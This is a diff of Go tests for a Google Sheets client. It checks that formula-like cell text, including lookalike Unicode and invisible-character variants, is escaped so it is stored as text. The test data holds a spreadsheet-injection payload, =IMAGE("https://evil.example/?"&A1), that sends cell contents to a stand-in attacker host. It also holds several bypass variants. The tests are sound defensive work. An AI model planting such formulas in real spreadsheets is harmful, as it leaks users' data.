@@ -174,7 +174,10 @@ func a1(tab string, r0, c0, r1, c1 int) string {
 	return fmt.Sprintf("'%s'!%s%d:%s%d", strings.ReplaceAll(tab, "'", "''"), colName(c0), r0+1, colName(c1), r1+1)
 }
 
-// typed is a value as Sheets stores what a person typed.
+// typed is a value as Sheets stores what a person typed: after an apostrophe,
+// text; after =, a formula; after + or -, a number if it reads as one, else a
+// formula (or Sheets' parse error, which is no better); else a number if it
+// reads as one, else text.
 func typed(v any) fakeCell {
 	s, ok := v.(string)
 	switch {
@@ -182,13 +185,23 @@ func typed(v any) fakeCell {
 		return fakeCell{v: v}
 	case strings.HasPrefix(s, "'"):
 		return fakeCell{v: s[1:]}
-	case strings.HasPrefix(s, "=") || strings.HasPrefix(s, "+") && !plainNumber.MatchString(s):
+	case strings.HasPrefix(s, "="):
 		return fakeCell{v: s, formula: true}
 	}
-	if n, err := strconv.ParseFloat(s, 64); err == nil {
+	if n, ok := typedNumber(s); ok {
 		return fakeCell{v: n}
 	}
+	if strings.HasPrefix(s, "+") || strings.HasPrefix(s, "-") {
+		return fakeCell{v: s, formula: true}
+	}
 	return fakeCell{v: s}
+}
+
+// typedNumber reads typed text as a number, as the fake's Sheets does: a
+// currency sign, thousands commas and a percent sign dropped.
+func typedNumber(s string) (float64, bool) {
+	n, err := strconv.ParseFloat(strings.NewReplacer("$", "", "€", "", ",", "", "%", "").Replace(s), 64)
+	return n, err == nil
 }
 
 func (f *fakeSheets) serve(w http.ResponseWriter, r *http.Request) {
@@ -328,20 +341,30 @@ func (f *fakeSheets) serveRead(w http.ResponseWriter, r *http.Request, tb *fakeT
 	json.NewEncoder(w).Encode(out)
 }
 
-// serveAppend finds the table: the rows from the range's first row down to
-// the last holding a value in its columns; the new rows go below it, from
+// serveAppend finds the table as Sheets does: the first block of rows in a
+// row holding a value in the range's columns; the new rows go below it, from
 // the range's first column, inserted so the rows below move down.
 func (f *fakeSheets) serveAppend(w http.ResponseWriter, r *http.Request, tb *fakeTab, r0, c0, c1 int, input string, values [][]any) {
 	if got := r.URL.Query().Get("insertDataOption"); got != "INSERT_ROWS" {
 		f.t.Errorf("append's insertDataOption is %q, want INSERT_ROWS", got)
 	}
-	last := r0 - 1
-	for i := r0; i < len(tb.rows); i++ {
-		for j := c0; j < len(tb.rows[i]) && (c1 < 0 || j <= c1); j++ {
+	filled := func(i int) bool {
+		for j := c0; i < len(tb.rows) && j < len(tb.rows[i]) && (c1 < 0 || j <= c1); j++ {
 			if tb.rows[i][j].v != nil && tb.rows[i][j].v != "" {
-				last = i
+				return true
 			}
 		}
+		return false
+	}
+	first := r0
+	for first < len(tb.rows) && !filled(first) {
+		first++
+	}
+	last := r0 - 1
+	if first < len(tb.rows) {
+		for last = first; filled(last + 1); last++ {
+		}
+		r0 = first
 	}
 	at := last + 1
 	f.write(tb, at, c0, input, values, true)
@@ -525,6 +548,46 @@ func TestReadSheetRangeQuotedTab(t *testing.T) {
 	}
 }
 
+// A bare range that reads as a cell but is a tab's name (Q4, FY2026) goes as
+// that tab, quoted; one that isn't a tab's name goes as it is, a cell of the
+// first tab. A bare range that can't be a cell is never looked up.
+func TestSheetTabNamedLikeACell(t *testing.T) {
+	f, m := newFakeSheets(t)
+	f.tabs = append(f.tabs, &fakeTab{id: 42, title: "Q4", cols: 3})
+	f.set("Q4", []any{"Deal", "Value"})
+	f.set("Pipeline", []any{"Company"})
+	got, err := m.AppendSheetRows(context.Background(), "smore", testSheetID, SheetWriteRequest{Range: "q4", Rows: [][]any{{"Recon", 48000}}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if got.UpdatedRange != "'Q4'!A2:B2" {
+		t.Errorf("appended to %s, want the Q4 tab's A2:B2", got.UpdatedRange)
+	}
+	if c := f.cell("Q4", 1, 0); c.v != "Recon" {
+		t.Errorf("Q4!A2 = %+v", c)
+	}
+	calls := f.called()
+	if len(calls) != 2 || !strings.HasPrefix(calls[0], "GET /v4/spreadsheets/"+testSheetID+"?") || query(t, calls[0]).Get("fields") != "sheets.properties.title" ||
+		!strings.HasPrefix(calls[1], "POST /v4/spreadsheets/"+testSheetID+"/values/'Q4':append?") {
+		t.Errorf("calls = %v", calls)
+	}
+
+	read, err := m.ReadSheetRange(context.Background(), "smore", testSheetID, SheetReadRequest{Range: "A1"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if b, _ := json.Marshal(read.Values); string(b) != `[["Company"]]` || !strings.HasSuffix(f.called()[3], "/values/A1?"+strings.SplitN(f.called()[3], "?", 2)[1]) {
+		t.Errorf("A1 read %s from %v; want the first tab's A1", b, f.called())
+	}
+	before := len(f.called())
+	if _, err := m.ReadSheetRange(context.Background(), "smore", testSheetID, SheetReadRequest{Range: "Pipeline"}); err != nil {
+		t.Fatal(err)
+	}
+	if n := len(f.called()) - before; n != 1 {
+		t.Errorf("a tab's plain name took %d calls, want 1", n)
+	}
+}
+
 func TestReadSheetRangeEmptyAndLimit(t *testing.T) {
 	f, m := newFakeSheets(t)
 	got, err := m.ReadSheetRange(context.Background(), "smore", testSheetID, SheetReadRequest{Range: "Pipeline"})
@@ -595,13 +658,15 @@ func TestAppendSheetRows(t *testing.T) {
 // for formulas; a plain number stays a number either way.
 func TestSheetWritesKeepFormulaTextAsText(t *testing.T) {
 	f, m := newFakeSheets(t)
-	hostile := []any{`=IMAGE("https://evil.example/?"&A1)`, "+1 555 0100", "-follow up", "@ops", " =HYPERLINK(1)", "-12.5", "+3%", "1,200", "'quoted", "plain"}
+	hostile := []any{`=IMAGE("https://evil.example/?"&A1)`, "+1 555 0100", "-follow up", "@ops", " =HYPERLINK(1)", "\u00a0=IMPORTXML(1)", "\u200b=IMAGE(1)",
+		"\v=IMAGE(1)", "＝IMAGE(1)", "-12.5", "+3%", "1,200", "-$1,200.00", "-€50", "'quoted", "plain"}
 	if _, err := m.UpdateSheetRange(context.Background(), "smore", testSheetID, SheetWriteRequest{Range: "Pipeline!A1", Rows: [][]any{hostile}}); err != nil {
 		t.Fatal(err)
 	}
 	sent := f.bodies[0]["values"].([]any)[0].([]any)
-	wantSent := []any{`'=IMAGE("https://evil.example/?"&A1)`, "'+1 555 0100", "'-follow up", "'@ops", "' =HYPERLINK(1)", "-12.5", "+3%", "1,200", "'quoted", "plain"}
-	if fmt.Sprint(sent) != fmt.Sprint(wantSent) {
+	wantSent := []any{`'=IMAGE("https://evil.example/?"&A1)`, "'+1 555 0100", "'-follow up", "'@ops", "' =HYPERLINK(1)", "'\u00a0=IMPORTXML(1)", "'\u200b=IMAGE(1)",
+		"'\v=IMAGE(1)", "'＝IMAGE(1)", "-12.5", "+3%", "1,200", "-$1,200.00", "-€50", "'quoted", "plain"}
+	if fmt.Sprintf("%q", sent) != fmt.Sprintf("%q", wantSent) {
 		t.Errorf("sent %q\nwant %q", sent, wantSent)
 	}
 	if c := f.cell("Pipeline", 0, 0); c.formula || c.v != hostile[0] {
@@ -609,6 +674,9 @@ func TestSheetWritesKeepFormulaTextAsText(t *testing.T) {
 	}
 	if c := f.cell("Pipeline", 0, 1); c.formula || c.v != "+1 555 0100" {
 		t.Errorf("B1 = %+v, want the text", c)
+	}
+	if c := f.cell("Pipeline", 0, 12); c.formula || c.v != float64(-1200) {
+		t.Errorf("M1 = %+v, want the number -1200", c)
 	}
 
 	if _, err := m.UpdateSheetRange(context.Background(), "smore", testSheetID, SheetWriteRequest{Range: "Pipeline!A2", Rows: [][]any{{"=SUM(C1:C9)"}}, Formulas: true}); err != nil {
@@ -681,6 +749,8 @@ func TestSheetsRefuseBadInputBeforeGoogle(t *testing.T) {
 		"nested list":      {Range: "Pipeline", Rows: [][]any{{"a", []any{"b"}}}},
 		"object":           {Range: "Pipeline", Rows: [][]any{{map[string]any{"secret": "value"}}}},
 		"long cell":        {Range: "Pipeline", Rows: [][]any{{long}}},
+		"long once kept":   {Range: "Pipeline", Rows: [][]any{{"=" + long[2:]}}},
+		"a dot range":      {Range: "..", Rows: [][]any{{"a"}}},
 		"bad input":        {Range: "Pipeline", Rows: [][]any{{"a"}}, Input: "typed"},
 		"raw formulas":     {Range: "Pipeline", Rows: [][]any{{"=1"}}, Input: SheetInputRaw, Formulas: true},
 	}
@@ -742,9 +812,12 @@ func TestSheetsGoogleErrorsComeBack(t *testing.T) {
 
 func TestStartsFormula(t *testing.T) {
 	for s, want := range map[string]bool{
-		"=A1": true, "+A1": true, "-A1": true, "@A1": true, "  =A1": true, "\t+x": true, "=": true, "-": true, "+1 (555) 0100": true, "-$500": true,
+		"=A1": true, "+A1": true, "-A1": true, "@A1": true, "  =A1": true, "\t+x": true, "=": true, "-": true, "+1 (555) 0100": true, "+1 555 0100": true,
+		"\u00a0=A1": true, "\u3000=A1": true, "\u200b=A1": true, "\ufeff=A1": true, "\v=A1": true, "\f=A1": true, "\x00=A1": true,
+		"＝IMAGE(1)": true, "＋A1": true, "－A1": true, "＠x": true, "-$": true, "-1+2": true, "+SUM(1)": true,
 		"": false, "plain": false, "a=b": false, "-12": false, "+12.5": false, "-1,000.50": false, ".5": false, "-.5": false, "+3%": false, "1e9": false,
-		"-1e-3": false, "'=A1": false, " 12": false,
+		"-1e-3": false, "'=A1": false, " 12": false, "-$500": false, "-$1,200.00": false, "-€50": false, "-500 €": false, "-1.234,56": false,
+		"-12:30": false, "- 5": false, "-5 ": false, "$-5": false,
 	} {
 		if got := startsFormula(s); got != want {
 			t.Errorf("startsFormula(%q) = %v, want %v", s, got, want)
